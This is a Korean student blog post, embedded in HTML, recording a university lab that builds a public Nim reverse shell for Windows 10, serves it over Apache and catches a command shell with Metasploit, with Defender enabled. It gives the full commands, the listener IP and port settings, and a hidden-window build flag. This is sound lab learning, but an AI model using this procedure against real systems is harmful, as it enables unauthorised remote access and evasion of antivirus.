@@ -1,0 +1,673 @@
+<!doctype html>
+<!--
+  Minimal Mistakes Jekyll Theme 4.26.2 by Michael Rose
+  Copyright 2013-2024 Michael Rose - mademistakes.com | @mmistakes
+  Free for personal and commercial use under the MIT license
+  https://github.com/mmistakes/minimal-mistakes/blob/master/LICENSE
+-->
+
+<html lang="ko-KR" class="no-js">
+  <head>
+    <meta charset="utf-8">
+
+<!-- begin _includes/seo.html --><title>Windows 10 Defender 우회 실습: Nim 리버스 셸로 원격 셸 획득 | EncryH.blog</title>
+<meta name="description" content="">
+
+
+  <meta name="author" content="Kang Humin">
+  
+  <meta property="article:author" content="Kang Humin">
+  
+
+
+<meta property="og:type" content="article">
+<meta property="og:locale" content="ko_KR">
+<meta property="og:site_name" content="EncryH.blog">
+<meta property="og:title" content="Windows 10 Defender 우회 실습: Nim 리버스 셸로 원격 셸 획득">
+<meta property="og:url" content="https://encryh.github.io/hacking/windows10-defender-nim-reverse-shell/">
+
+
+  <meta property="og:description" content="">
+
+
+
+  <meta property="og:image" content="https://encryh.github.io/image/2026-10-11-windows10-defender-nim-reverse-shell/hero-defender-lab.png">
+
+
+
+
+
+  <meta property="article:published_time" content="2026-10-11T03:25:00+09:00">
+
+
+
+
+
+  
+
+  
+
+
+<link rel="canonical" href="https://encryh.github.io/hacking/windows10-defender-nim-reverse-shell/">
+
+
+
+
+
+
+
+
+
+
+
+  <meta name="naver-site-verification" content="3c15c6d78f6cd1cbe01cad2c8d186ed9c12876b5">
+
+
+<!-- end _includes/seo.html -->
+
+
+
+  <link href="/feed.xml" type="application/atom+xml" rel="alternate" title="EncryH.blog Feed">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<script>
+  document.documentElement.className = document.documentElement.className.replace(/\bno-js\b/g, '') + ' js ';
+  
+</script>
+
+<!-- For all browsers -->
+<link rel="stylesheet" href="/assets/css/main.css">
+<link rel="preload" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@latest/css/all.min.css" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@latest/css/all.min.css"></noscript>
+
+
+
+    <!-- start custom head snippets -->
+
+<link rel="icon" href="/favicon.ico?v=1" sizes="any">
+<link rel="icon" type="image/svg+xml" href="/favicon.svg?v=1">
+<link rel="apple-touch-icon" sizes="180x180" href="/assets/images/apple-touch-icon.png?v=1">
+
+<!-- Pretendard font -->
+<link rel="stylesheet" as="style" crossorigin href="https://cdn.jsdelivr.net/gh/orioncactus/pretendard@v1.3.9/dist/web/variable/pretendardvariable-dynamic-subset.min.css" />
+
+<!-- end custom head snippets -->
+
+    <link rel="stylesheet" href="/assets/css/personal.css?v=1797596109">
+    
+  </head>
+  <body class="personal-site layout--single">
+    <a class="personal-skip" href="#main">본문 바로가기</a>
+    <header class="personal-header">
+      <a class="personal-logo" href="/" aria-label="KangHumin 홈">KangHumin<span>.</span></a>
+      <nav class="personal-nav" aria-label="주 메뉴">
+        <a href="/about/">About</a>
+        <a href="/projects/">Projects</a>
+        <a href="/blog/" aria-current="page">Blog</a>
+        <a href="/research/">Research</a>
+      </nav>
+      <nav class="personal-socials" aria-label="소셜 프로필">
+        
+        
+          
+          
+          <a class="personal-social" href="https://github.com/EncryH" aria-label="GitHub 프로필">
+            
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .75a11.25 11.25 0 0 0-3.56 21.92c.56.1.77-.24.77-.54v-2.1c-3.13.68-3.79-1.33-3.79-1.33-.51-1.3-1.25-1.65-1.25-1.65-1.02-.7.08-.69.08-.69 1.13.08 1.72 1.16 1.72 1.16 1.01 1.72 2.64 1.22 3.28.93.1-.73.39-1.22.71-1.5-2.5-.29-5.13-1.25-5.13-5.56 0-1.23.44-2.23 1.16-3.02-.12-.29-.5-1.43.11-2.98 0 0 .95-.3 3.1 1.15a10.8 10.8 0 0 1 5.64 0c2.15-1.45 3.1-1.15 3.1-1.15.61 1.55.23 2.69.11 2.98.72.79 1.16 1.79 1.16 3.02 0 4.32-2.63 5.27-5.14 5.55.4.35.76 1.04.76 2.1v3.09c0 .3.21.65.78.54A11.25 11.25 0 0 0 12 .75Z"/></svg>
+              
+          </a>
+          
+        
+          
+          
+          <a class="personal-social" href="https://www.linkedin.com/in/%ED%9B%84%EB%AF%BC-%EA%B0%95-b278b03b5/" aria-label="LinkedIn 프로필">
+            
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="#0A66C2" aria-hidden="true"><path d="M20.447 20.452h-3.554v-5.569c0-1.328-.027-3.037-1.852-3.037-1.853 0-2.136 1.445-2.136 2.939v5.667H9.351V9h3.414v1.561h.049c.476-.9 1.637-1.85 3.37-1.85 3.601 0 4.267 2.37 4.267 5.455v6.286ZM5.337 7.433a2.062 2.062 0 1 1 0-4.124 2.062 2.062 0 0 1 0 4.124Zm1.782 13.019H3.555V9h3.564v11.452ZM22.225 0H1.771C.792 0 0 .774 0 1.729v20.542C0 23.227.792 24 1.771 24h20.451C23.2 24 24 23.227 24 22.271V1.729C24 .774 23.2 0 22.222 0h.003Z"/></svg>
+              
+          </a>
+          
+        
+          
+          
+          <a class="personal-social" href="https://instagram.com/h07zzm" aria-label="Instagram 프로필">
+            
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                <defs><linearGradient id="header-instagram-gradient" x1="0%" y1="100%" x2="100%" y2="0%"><stop offset="0%" stop-color="#FFDC80"/><stop offset="25%" stop-color="#FCAF45"/><stop offset="50%" stop-color="#E1306C"/><stop offset="75%" stop-color="#C13584"/><stop offset="100%" stop-color="#5851DB"/></linearGradient></defs>
+                <rect width="24" height="24" rx="5.5" fill="url(#header-instagram-gradient)"/>
+                <rect x="5.2" y="5.2" width="13.6" height="13.6" rx="4" stroke="#fff" stroke-width="1.8"/>
+                <circle cx="12" cy="12" r="3.4" stroke="#fff" stroke-width="1.8"/>
+                <circle cx="16.5" cy="7.5" r="1.1" fill="#fff"/>
+              </svg>
+            
+          </a>
+          
+        
+      </nav>
+    </header>
+    <div class="initial-content">
+
+
+
+
+  
+    
+
+
+
+<nav class="breadcrumbs">
+  <ol itemscope itemtype="https://schema.org/BreadcrumbList">
+    
+    
+    
+      
+        <li itemprop="itemListElement" itemscope itemtype="https://schema.org/ListItem">
+          <a href="/" itemprop="item"><span itemprop="name">Home</span></a>
+
+          <meta itemprop="position" content="1" />
+        </li>
+        <span class="sep">/</span>
+      
+      
+        
+        <li itemprop="itemListElement" itemscope itemtype="https://schema.org/ListItem">
+          
+            
+            <a href="/blog/?category=Hacking" itemprop="item"><span itemprop="name">Hacking</span></a>
+          
+          <meta itemprop="position" content="2" />
+        </li>
+        <span class="sep">/</span>
+      
+    
+      
+      
+        <li class="current">Windows 10 Defender 우회 실습: Nim 리버스 셸로 원격 셸 획득</li>
+      
+    
+  </ol>
+</nav>
+
+  
+
+
+<div id="main" role="main">
+  
+
+
+  <article class="page" itemscope itemtype="https://schema.org/CreativeWork">
+    <meta itemprop="headline" content="Windows 10 Defender 우회 실습: Nim 리버스 셸로 원격 셸 획득">
+    <meta itemprop="description" content="">
+    <meta itemprop="datePublished" content="2026-10-11T03:25:00+09:00">
+    
+
+    <div class="page__inner-wrap">
+      
+        <header class="page__header-tistory">
+          
+            <span class="page__category-label">Hacking</span>
+          
+          <h1 id="page-title" class="page__title" itemprop="headline">
+            <a href="https://encryh.github.io/hacking/windows10-defender-nim-reverse-shell/" itemprop="url">Windows 10 Defender 우회 실습: Nim 리버스 셸로 원격 셸 획득
+</a>
+          </h1>
+          <div class="page__header-meta">
+            <span class="page__header-author">Kang Humin</span>
+            
+              <span class="page__header-sep">&nbsp;&nbsp;|&nbsp;&nbsp;</span>
+              <span class="page__header-date">2026. 10. 11. 03:25</span>
+            
+          </div>
+          <hr class="page__header-divider">
+        </header>
+      
+
+      <section class="page__content e-content" itemprop="text">
+        
+          <aside class="sidebar__right ">
+            <nav class="toc">
+              <details class="toc__toggle" open>
+                <summary class="nav__title"><i class="fas fa-file-alt"></i> 목차</summary>
+                <ul class="toc__menu"><li><a href="#실습-개요">실습 개요</a></li><li><a href="#전체-흐름">전체 흐름</a></li><li><a href="#1-nim-리버스-셸-소스-다운로드">1. Nim 리버스 셸 소스 다운로드</a></li><li><a href="#2-소스-내-lhost--lport-수정">2. 소스 내 LHOST / LPORT 수정</a></li><li><a href="#3-nimcfg-생성-mingw-크로스-컴파일러-지정">3. nim.cfg 생성 (MinGW 크로스 컴파일러 지정)</a></li><li><a href="#4-windows용-exe-빌드">4. Windows용 .exe 빌드</a></li><li><a href="#5-apache-웹-서버에-exe-파일-업로드">5. Apache 웹 서버에 .exe 파일 업로드</a></li><li><a href="#6-metasploit-multihandler-실행">6. Metasploit multi/handler 실행</a></li><li><a href="#7-파일-다운로드-후-실행--셸-획득">7. 파일 다운로드 후 실행 → 셸 획득</a></li><li><a href="#8-windows-10-defender-검사">8. Windows 10 Defender 검사</a><ul><li><a href="#확인-결과">확인 결과</a></li></ul></li><li><a href="#최종-결과">최종 결과</a></li><li><a href="#느낀-점">느낀 점</a></li><li><a href="#참고">참고</a></li><li><a href="#실습-영상">실습 영상</a></li></ul>
+              </details>
+            </nav>
+          </aside>
+        
+        <p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/hero-defender-lab.png" alt="Kali Linux와 Windows 10 가상머신으로 구성한 격리 보안 실습 환경" /></p>
+
+<blockquote>
+  <p>본인이 관리하는 <strong>격리된 가상환경(Kali Linux ↔ Windows 10 22H2)</strong> 에서 진행한 대학 보안 실습 기록이다. 허가받지 않은 시스템에서는 실행하면 안 된다.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="실습-개요">실습 개요</h2>
+
+<p>Kali Linux에서 Nim으로 작성된 리버스 셸을 Windows x64 PE 파일로 크로스 컴파일하고, Windows 10 22H2 가상머신에서 실행시켜 Kali의 Handler로 원격 셸을 획득하는 과제다.</p>
+
+<table>
+  <thead>
+    <tr>
+      <th>구분</th>
+      <th>환경</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td><strong>Kali (리스너)</strong></td>
+      <td>192.168.64.2</td>
+    </tr>
+    <tr>
+      <td><strong>Windows 10 (대상)</strong></td>
+      <td>192.168.64.6</td>
+    </tr>
+    <tr>
+      <td><strong>방어 환경</strong></td>
+      <td>Windows Defender <strong>활성화 상태</strong></td>
+    </tr>
+    <tr>
+      <td><strong>공격 방식</strong></td>
+      <td>Nim 기반 Reverse Shell</td>
+    </tr>
+    <tr>
+      <td><strong>컴파일러</strong></td>
+      <td>Nim + MinGW-w64 (크로스 컴파일)</td>
+    </tr>
+    <tr>
+      <td><strong>파일 전달</strong></td>
+      <td>Apache2 웹 서버</td>
+    </tr>
+    <tr>
+      <td><strong>C2 리스너</strong></td>
+      <td>Metasploit <code class="language-plaintext highlighter-rouge">multi/handler</code></td>
+    </tr>
+    <tr>
+      <td><strong>Handler payload</strong></td>
+      <td><code class="language-plaintext highlighter-rouge">windows/x64/shell_reverse_tcp</code></td>
+    </tr>
+    <tr>
+      <td><strong>획득 세션</strong></td>
+      <td><code class="language-plaintext highlighter-rouge">shell x64/windows</code></td>
+    </tr>
+    <tr>
+      <td><strong>최종 결과</strong></td>
+      <td>✅ <strong>원격 command shell 획득</strong></td>
+    </tr>
+  </tbody>
+</table>
+
+<blockquote>
+  <p>⚠️ 최종 세션은 Meterpreter가 아니라 <strong>Windows command shell</strong> 이다.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="전체-흐름">전체 흐름</h2>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/workflow-overview.png" alt="소스 준비부터 결과 확인까지의 실습 흐름" /></p>
+
+<hr />
+
+<h2 id="1-nim-리버스-셸-소스-다운로드">1. Nim 리버스 셸 소스 다운로드</h2>
+
+<p>Nim 언어로 작성된 리버스 셸 소스를 Kali로 가져온다. Nim은 Python과 유사한 문법에 C 수준의 성능을 내는 컴파일 언어로, 크로스 컴파일과 단일 실행 파일 생성에 강점이 있다.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git clone https://github.com/Sn1r/Nim-Reverse-Shell.git
+<span class="nb">cd </span>Nim-Reverse-Shell
+</code></pre></div></div>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>Cloning into 'Nim-Reverse-Shell'...
+remote: Enumerating objects: 13, done.
+remote: Counting objects: 100% (13/13), done.
+remote: Compressing objects: 100% (13/13), done.
+remote: Total 13 (delta 2), reused 0 (delta 0), pack-reused 0
+Receiving objects: 100% (13/13), 4.22 KiB | 4.22 MiB/s, done.
+Resolving deltas: 100% (2/2), done.
+</code></pre></div></div>
+
+<hr />
+
+<h2 id="2-소스-내-lhost--lport-수정">2. 소스 내 LHOST / LPORT 수정</h2>
+
+<p><code class="language-plaintext highlighter-rouge">rev_shell.nim</code> 파일을 열어 <strong>연결을 받을 Kali의 IP와 리스너 포트</strong> 를 지정한다.</p>
+
+<p>리버스 셸은 <strong>Windows가 Kali로 먼저 연결을 시작</strong>하는 구조이므로, <code class="language-plaintext highlighter-rouge">v1</code>에는 반드시 <strong>Kali의 IP</strong>가 들어가야 한다. 인바운드 방화벽이 막혀 있어도 아웃바운드 연결만 허용되면 통신이 성립한다.</p>
+
+<div class="language-nim highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">var</span>
+  <span class="n">v</span> <span class="o">=</span> <span class="n">newSocket</span><span class="p">()</span>
+  <span class="n">v1</span> <span class="o">=</span> <span class="s">"192.168.64.2"</span>   <span class="c"># Kali (리스너) IP</span>
+  <span class="n">v2</span> <span class="o">=</span> <span class="s">"4444"</span>           <span class="c"># Listener Port</span>
+</code></pre></div></div>
+
+<hr />
+
+<h2 id="3-nimcfg-생성-mingw-크로스-컴파일러-지정">3. nim.cfg 생성 (MinGW 크로스 컴파일러 지정)</h2>
+
+<p>Kali의 기본 gcc를 사용하면 <strong>Linux ELF 바이너리</strong> 가 생성되어 Windows에서 실행할 수 없다. Nim이 <strong>Windows용 PE 파일을 생성하도록 MinGW-w64 크로스 컴파일러를 명시적으로 지정</strong>한다.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> <span class="o">&gt;</span> nim.cfg <span class="o">&lt;&lt;</span> <span class="sh">'</span><span class="no">EOF</span><span class="sh">'
+@if mingw:
+  gcc.exe = "x86_64-w64-mingw32-gcc"
+  gcc.linkerexe = "x86_64-w64-mingw32-gcc"
+@end
+</span><span class="no">EOF
+</span></code></pre></div></div>
+
+<p>이 설정이 없으면 Nim은 <code class="language-plaintext highlighter-rouge">/usr/bin/gcc</code>를 사용해 리눅스용 실행 파일을 만들게 되므로 <strong>반드시 필요</strong>하다.</p>
+
+<hr />
+
+<h2 id="4-windows용-exe-빌드">4. Windows용 .exe 빌드</h2>
+
+<p>MinGW 크로스 컴파일러를 이용하여 <strong>Windows에 배포할 x64 PE 파일</strong> 을 생성한다.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nim c <span class="nt">-d</span>:mingw <span class="nt">--app</span>:gui <span class="nt">-d</span>:release <span class="nt">-d</span>:danger rev_shell.nim
+</code></pre></div></div>
+
+<table>
+  <thead>
+    <tr>
+      <th>옵션</th>
+      <th>역할</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">-d:mingw</code></td>
+      <td>MinGW를 이용한 Windows 크로스 컴파일</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">--app:gui</code></td>
+      <td>GUI 서브시스템 실행 파일 생성 (콘솔 창 없이 은밀 실행)</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">-d:release</code></td>
+      <td>Release 최적화 적용</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">-d:danger</code></td>
+      <td>일부 런타임 검사 최소화</td>
+    </tr>
+  </tbody>
+</table>
+
+<p><strong>빌드 결과</strong>:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>Hint: used config file '/root/Nim-Reverse-Shell/nim.cfg'
+Hint: mm: orc; threads: on; opt: speed; options: -d:danger
+63381 lines; 1.886s; 91.402MiB peakmem; proj: /root/Nim-Reverse-Shell/rev_shell.nim
+[SuccessX]
+</code></pre></div></div>
+
+<p>빌드 완료 후 <code class="language-plaintext highlighter-rouge">file</code> 명령으로 Windows x86-64용 PE32+ 실행 파일이 생성된 것을 확인했다.</p>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/build-result.png" alt="Windows x64용 PE 실행 파일 생성 확인" /></p>
+
+<hr />
+
+<h2 id="5-apache-웹-서버에-exe-파일-업로드">5. Apache 웹 서버에 .exe 파일 업로드</h2>
+
+<p>생성된 페이로드를 <strong>Kali의 Apache 웹 루트로 이동</strong> 시켜 Windows에서 브라우저로 다운로드할 수 있게 준비한다.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo mkdir</span> <span class="nt">-p</span> /var/www/html/test
+<span class="nb">sudo cp </span>rev_shell.exe /var/www/html/test/
+<span class="nb">sudo </span>systemctl start apache2
+</code></pre></div></div>
+
+<p><strong>접근 URL</strong>: <code class="language-plaintext highlighter-rouge">http://192.168.64.2/test/rev_shell.exe</code></p>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/apache-transfer.png" alt="격리된 Apache 서버에 배치된 Windows 실행 파일" /></p>
+
+<hr />
+
+<h2 id="6-metasploit-multihandler-실행">6. Metasploit multi/handler 실행</h2>
+
+<p>Metasploit <code class="language-plaintext highlighter-rouge">multi/handler</code>로 <strong>역방향 연결을 수신할 리스너</strong>를 대기시킨다. 소스 코드의 <code class="language-plaintext highlighter-rouge">v1</code>/<code class="language-plaintext highlighter-rouge">v2</code> 값과 반드시 일치해야 한다.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>msfconsole
+use exploit/multi/handler
+<span class="nb">set </span>PAYLOAD windows/x64/shell_reverse_tcp
+<span class="nb">set </span>LHOST 192.168.64.2
+<span class="nb">set </span>LPORT 4444
+exploit <span class="nt">-j</span>
+</code></pre></div></div>
+
+<p><strong>실행 결과</strong>:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>[*] Started reverse TCP handler on 192.168.64.2:4444
+[*] Exploit running as background job 0.
+</code></pre></div></div>
+
+<p>소스 코드의 IP·포트와 Handler의 <code class="language-plaintext highlighter-rouge">LHOST</code>·<code class="language-plaintext highlighter-rouge">LPORT</code>가 일치해야 한다.</p>
+
+<hr />
+
+<h2 id="7-파일-다운로드-후-실행--셸-획득">7. 파일 다운로드 후 실행 → 셸 획득</h2>
+
+<p><strong>Windows 10</strong> 에서 브라우저로 <code class="language-plaintext highlighter-rouge">http://192.168.64.2/test/rev_shell.exe</code>를 다운로드하고 <strong>관리자 권한으로 실행</strong>한다.</p>
+
+<p>파일 실행 후 <code class="language-plaintext highlighter-rouge">Command shell session 1 opened</code>가 출력됐고, 세션 유형은 <code class="language-plaintext highlighter-rouge">shell x64/windows</code>로 표시됐다. 세션에 접속해 <code class="language-plaintext highlighter-rouge">whoami</code>와 <code class="language-plaintext highlighter-rouge">systeminfo</code>가 실행되는 것도 확인했다.</p>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/shell-session.png" alt="Windows x64 command shell 세션 생성과 대상 계정 확인" /></p>
+
+<h2 id="8-windows-10-defender-검사">8. Windows 10 Defender 검사</h2>
+
+<p>원격 셸을 획득한 뒤 <strong>“Defender가 켜진 상태에서 이 페이로드가 탐지되는가?”</strong> 를 검증했다. <strong>Windows 보안 → 바이러스 및 위협 방지 → 검사 옵션</strong>에서 <code class="language-plaintext highlighter-rouge">rev_shell.exe</code>를 사용자 지정 검사했다.</p>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/defender-scan-action.png" alt="Windows 탐색기에서 Microsoft Defender 검사 선택" /></p>
+
+<p><img src="/image/2026-10-11-windows10-defender-nim-reverse-shell/defender-scan-result.png" alt="Windows Security 검사 결과 화면" /></p>
+
+<h3 id="확인-결과">확인 결과</h3>
+
+<table>
+  <thead>
+    <tr>
+      <th>위치</th>
+      <th>상태</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td><strong>Kali</strong></td>
+      <td>원격 셸 세션 활성 상태</td>
+    </tr>
+    <tr>
+      <td><strong>Windows</strong></td>
+      <td>현재 위협 없음, 검사 파일 수 0개</td>
+    </tr>
+  </tbody>
+</table>
+
+<p>실행 파일과 원격 셸 동작은 확인했지만, Defender 화면에는 <code class="language-plaintext highlighter-rouge">0개 파일을 검사했습니다</code>라고 표시되어 있다. 따라서 이 캡처만으로 해당 파일의 사용자 지정 검사 결과까지 입증할 수는 없다.</p>
+
+<hr />
+
+<h2 id="최종-결과">최종 결과</h2>
+
+<table>
+  <thead>
+    <tr>
+      <th>항목</th>
+      <th>결과</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td>Windows x64 PE 파일 생성</td>
+      <td>✅ 성공</td>
+    </tr>
+    <tr>
+      <td>Windows 10에서 실행</td>
+      <td>✅ 성공</td>
+    </tr>
+    <tr>
+      <td>Kali Handler 연결</td>
+      <td>✅ 성공</td>
+    </tr>
+    <tr>
+      <td>원격 command shell 획득</td>
+      <td>✅ 성공</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">whoami</code> / <code class="language-plaintext highlighter-rouge">systeminfo</code> 원격 실행</td>
+      <td>✅ 성공</td>
+    </tr>
+    <tr>
+      <td>Defender 화면</td>
+      <td>현재 위협 없음, 검사 파일 수 0개</td>
+    </tr>
+    <tr>
+      <td>과제 보고서 제출</td>
+      <td>✅ 완료</td>
+    </tr>
+  </tbody>
+</table>
+
+<p><strong>정확히 무엇을 성공한 것인가</strong></p>
+
+<blockquote>
+  <p>이번 실습은 Windows 자체의 CVE를 악용한 권한 상승이나 Meterpreter 세션 획득이 <strong>아니다</strong>. 정확한 표현은 “<strong>Nim으로 작성된 리버스 셸을 Kali Linux에서 Windows x64 실행 파일로 크로스 컴파일하고, 격리된 Windows 10 22H2 VM에서 실행하여 Metasploit <code class="language-plaintext highlighter-rouge">multi/handler</code>에 command shell 세션을 생성한 것</strong>“이다.</p>
+</blockquote>
+
+<p>Defender 탐지 여부는 Windows와 Defender 버전, 보안 인텔리전스, 보호 설정, 빌드 결과에 따라 달라질 수 있으므로 <strong>모든 Windows 환경에 일반화할 수는 없다.</strong></p>
+
+<hr />
+
+<h2 id="느낀-점">느낀 점</h2>
+
+<p>솔직히 시작할 때는 가볍게 봤다. Metasploit을 쓰고 CVE 하나 찾으면 뚫리겠지 싶었다. 그런데 막상 부딪혀 보니 Defender는 생각보다 훨씬 많은 방식을 탐지했고, 인터넷에 공개된 방법들도 대부분 바로 막혔다.</p>
+
+<p>C의 Fiber 방식도 해보고 Unified Remote 취약점도 시도했다. Unified Remote는 관리자 명령 프롬프트를 띄우는 것까지는 됐지만, 파일을 내려받는 순간 <code class="language-plaintext highlighter-rouge">Trojan:Win32/Ceprolad.A</code>로 탐지됐다. 그때 취약점을 통해 명령을 실행하는 것과 Defender를 통과해 최종 셸을 얻는 것은 완전히 다른 문제라는 걸 느꼈다.</p>
+
+<p>Nim 방식으로 command shell 세션은 획득했지만, 이 세션을 Meterpreter 방식으로 전환하는 데는 성공하지 못했다. 따라서 이번 과제 결과는 Meterpreter가 아닌 command shell 획득으로 정리했다.</p>
+
+<p>보고서를 작성할 때는 Defender 화면에 위협이 없다고 나온 것만 확인했다. 다시 보니 같은 화면에 <code class="language-plaintext highlighter-rouge">0개 파일을 검사했습니다</code>라고 표시되어 있었다. 다음에는 Defender 설정과 검사 대상, 보호 기록까지 같이 남겨야 결과를 더 정확하게 설명할 수 있을 것 같다.</p>
+
+<hr />
+
+<h2 id="참고">참고</h2>
+
+<ul>
+  <li><strong>Nim 리버스 셸 소스</strong>: https://github.com/Sn1r/Nim-Reverse-Shell.git</li>
+</ul>
+
+<hr />
+
+<h2 id="실습-영상">실습 영상</h2>
+
+<video controls="" playsinline="" preload="metadata" poster="/image/2026-10-11-windows10-defender-nim-reverse-shell/hero-defender-lab.png" style="width: 100%; height: auto;">
+  <source src="/video/2026-10-11-windows10-defender-nim-reverse-shell/windows10-defender-lab.m4v" type="video/mp4" />
+  브라우저가 영상 재생을 지원하지 않습니다.
+</video>
+
+        
+
+        
+          <div class="post-tags">
+            <span class="post-tags__badge">Tag</span>
+            
+              <span class="post-tags__item">Windows10,</span>
+            
+              <span class="post-tags__item">MicrosoftDefender,</span>
+            
+              <span class="post-tags__item">Nim,</span>
+            
+              <span class="post-tags__item">ReverseShell,</span>
+            
+              <span class="post-tags__item">Metasploit,</span>
+            
+              <span class="post-tags__item">KaliLinux,</span>
+            
+              <span class="post-tags__item">보안실습</span>
+            
+          </div>
+        
+
+        <div class="post-author-card">
+          <div class="post-author-card__info">
+            <a href="/" class="post-author-card__name">Kang Humin</a>
+            <p class="post-author-card__bio">AI · Security 기술 블로그</p>
+          </div>
+          
+            <a href="/">
+              <img class="post-author-card__avatar" src="/assets/images/profile.png" alt="Kang Humin">
+            </a>
+          
+        </div>
+      </section>
+    </div>
+
+    
+      <div class="page__comments">
+  
+  
+      <h4 class="page__comments-title">댓글남기기</h4>
+      <section id="disqus_thread"></section>
+    
+</div>
+
+    
+  </article>
+</div>
+</div>
+    <footer class="personal-footer">
+      <a href="/">© 2026 Kang Humin</a>
+      <div><a href="/blog/">All Posts</a><a href="/feed.xml">RSS</a><a href="https://github.com/EncryH">GitHub</a></div>
+      
+      
+      <span class="personal-visitor-counter" data-visitor-site="https://encryh.github.io" data-visitor-snapshot-at="2026-12-03T08:48:19+09:00" data-visitor-snapshot-today="1">오늘 방문자 —</span>
+      
+    </footer>
+    
+      <script src="/assets/js/visitor-counter.js?v=1797596109" async></script>
+    
+    
+  <script src="/assets/js/main.min.js"></script>
+
+
+
+
+<script src="/assets/js/lunr/lunr.min.js"></script>
+<script src="/assets/js/lunr/lunr-store.js"></script>
+<script src="/assets/js/lunr/lunr-en.js"></script>
+
+
+
+
+  <!-- Global site tag (gtag.js) - Google Analytics -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-JQNMXJ0Q8Y"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-JQNMXJ0Q8Y', { 'anonymize_ip': false});
+</script>
+
+
+
+
+
+
+    
+  <script>
+    var disqus_config = function () {
+      this.page.url = "https://encryh.github.io/hacking/windows10-defender-nim-reverse-shell/";  /* Replace PAGE_URL with your page's canonical URL variable */
+      this.page.identifier = "/hacking/windows10-defender-nim-reverse-shell"; /* Replace PAGE_IDENTIFIER with your page's unique identifier variable */
+    };
+    (function() { /* DON'T EDIT BELOW THIS LINE */
+      var d = document, s = d.createElement('script');
+      s.src = 'https://EncryH.disqus.com/embed.js';
+      s.setAttribute('data-timestamp', +new Date());
+      (d.head || d.body).appendChild(s);
+    })();
+  </script>
+<noscript>Please enable JavaScript to view the <a href="https://disqus.com/?ref_noscript">comments powered by Disqus.</a></noscript>
+
+
+  
+
+
+
+
+    <script src="/assets/js/personal.js?v=1797596109" defer></script>
+  </body>
+</html>
